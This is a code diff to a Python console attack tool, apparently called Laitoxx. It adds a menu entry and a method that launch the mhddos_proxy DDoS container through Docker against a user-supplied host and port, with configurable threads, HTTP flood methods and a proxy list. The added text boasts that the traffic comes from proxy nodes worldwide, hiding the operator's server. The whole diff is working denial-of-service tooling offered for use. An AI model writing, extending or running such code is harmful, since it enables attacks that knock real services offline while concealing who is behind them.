@@ -5,6 +5,9 @@ import time
 import threading
 import datetime
 import urllib.request
+import subprocess
+import json
+import os
 
 from rich.console import Console
 from rich.table import Table
@@ -115,12 +118,13 @@ class ConsoleApp:
         if self.unsafe:
             poo_label += "  [yellow](unsafe mode)[/yellow]"
         menu.add_row("8", poo_label)
+        menu.add_row("9", "[bold]mhddos_proxy[/bold]  — Distributed proxy-based attack (Docker)")
         menu.add_row("0", "[bold red]Exit[/bold red]")
         console.print(Panel(menu, title="[bold]Main Menu[/bold]",
                             border_style="bright_blue", box=box.ROUNDED))
 
         choice = _safe_ask("[cyan]▸[/cyan]",
-                            choices=["0","1","2","3","4","5","6","7","8"],
+                            choices=["0","1","2","3","4","5","6","7","8","9"],
                             default="1", show_choices=False)
         {
             "1": self._quick_attack,
@@ -131,6 +135,7 @@ class ConsoleApp:
             "6": self._settings_menu,
             "7": self._proxies_menu,
             "8": self._poo_menu,
+            "9": self._mhddos_proxy,
             "0": self._exit,
         }[choice]()
 
@@ -960,6 +965,93 @@ class ConsoleApp:
                 console.print(f"[green]✓ Saved to {escape(path)}[/green]")
             except Exception as e:
                 console.print(f"[red]Error: {e}[/red]")
+
+    def _mhddos_proxy(self) -> None:
+        """Run mhddos_proxy via Docker using distributed proxy nodes."""
+        console.clear()
+        console.print(Rule("[bold cyan]mhddos_proxy — Distributed DDoS (Docker)[/bold cyan]"))
+        console.print()
+        console.print("[dim]Traffic comes from external proxy coordinators — your VPS only sends commands.[/dim]")
+        console.print()
+
+        result = self._ask_target()
+        if result is None:
+            _safe_ask("[dim]Press Enter[/dim]", default="")
+            return
+        target, ttype = result
+        port = IntPrompt.ask("[bold]Port[/bold]", default=self.settings["default_port"])
+
+        s = self.settings
+        duration = clamp(IntPrompt.ask("[bold]Duration[/bold] (sec)", default=s["default_duration"]), 1, s["max_duration"])
+        threads  = clamp(IntPrompt.ask("[bold]Threads[/bold]",        default=s["default_threads"]),  1, s["max_threads"])
+
+        # Build proxy list argument
+        proxy_file = os.path.join(os.path.dirname(os.path.abspath(__file__)),
+                                   "..", "..", ".config", "proxies.json")
+        proxy_path = os.path.normpath(proxy_file)
+        proxies_count = len(self.proxies)
+        if not self.proxies:
+            console.print("[yellow]⚠ No proxies configured — using mhddos_proxy built-in proxy pool[/yellow]")
+            proxy_arg = ""
+        else:
+            console.print(f"[green]Using {proxies_count} proxies from Laitoxx proxy list[/green]")
+            proxy_arg = f"--proxies {proxy_path}"
+
+        console.print()
+        console.print(f"[bold]Launching mhddos_proxy → {target}:{port}[/bold]")
+        console.print(f"duration={duration}s threads={threads} proxies={proxies_count}")
+        console.print()
+
+        docker_cmd = (
+            f"docker run --rm --pull always "
+            f"ghcr.io/porthole-ascend-cinnamon/mhddos_proxy "
+            f"tcp://{target}:{port} "
+            f"-t {threads} "
+            f"--http-methods GET POST STRESS "
+            f"{proxy_arg} "
+            f"--debug"
+        )
+
+        console.print(Panel(
+            f"[bold]Docker command:[/bold]\n\n"
+            f"  [cyan]{docker_cmd}[/cyan]\n\n"
+            f"[dim]Your VPS only sends coordination commands — attack traffic comes from external proxy nodes worldwide.[/dim]",
+            title="[bold]mhddos_proxy Configuration[/bold]",
+            border_style="cyan", expand=False,
+        ))
+
+        if not Confirm.ask("[yellow]Launch mhddos_proxy attack?[/yellow]", default=True):
+            _safe_ask("[dim]Press Enter to return[/dim]", default="")
+            return
+
+        try:
+            console.print()
+            console.print("[bold green]Running mhddos_proxy (Ctrl+C to stop)...[/bold green]")
+            process = subprocess.Popen(
+                docker_cmd, shell=True,
+                stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                text=True, bufsize=1
+            )
+            for line in iter(process.stdout.readline, ''):
+                console.print(line.rstrip())
+            process.wait()
+            console.print()
+            console.print("[bold green]✓ mhddos_proxy attack finished[/bold green]")
+        except KeyboardInterrupt:
+            console.print()
+            console.print("[yellow]Stopping mhddos_proxy...[/yellow]")
+            process.terminate()
+            try:
+                process.wait(timeout=5)
+            except subprocess.TimeoutExpired:
+                process.kill()
+            console.print("[yellow]Stopped[/yellow]")
+        except FileNotFoundError:
+            console.print("[red]✗ Docker not found. Install: apt-get install docker.io[/red]")
+        except Exception as e:
+            console.print(f"[red]✗ Error: {e}[/red]")
+
+        _safe_ask("[dim]Press Enter to return[/dim]", default="")
 
     # ══════════════════════════════════════════════════════════════════════
     #  Exit
